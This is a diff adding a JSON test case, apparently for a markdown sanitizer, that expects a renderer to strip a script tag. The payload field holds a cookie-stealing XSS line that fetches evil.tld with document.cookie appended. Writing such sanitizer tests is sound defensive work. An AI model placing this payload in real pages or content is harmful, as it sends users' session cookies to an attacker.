@@ -1,0 +1,7 @@
+{
+ "id": "sec-md-script-tag",
+ "threat": "T-09",
+ "surface": "markdown",
+ "payload": "<script>fetch('https://evil.tld/'+document.cookie)</script>\n\nhello",
+ "expect": "strip"
+}
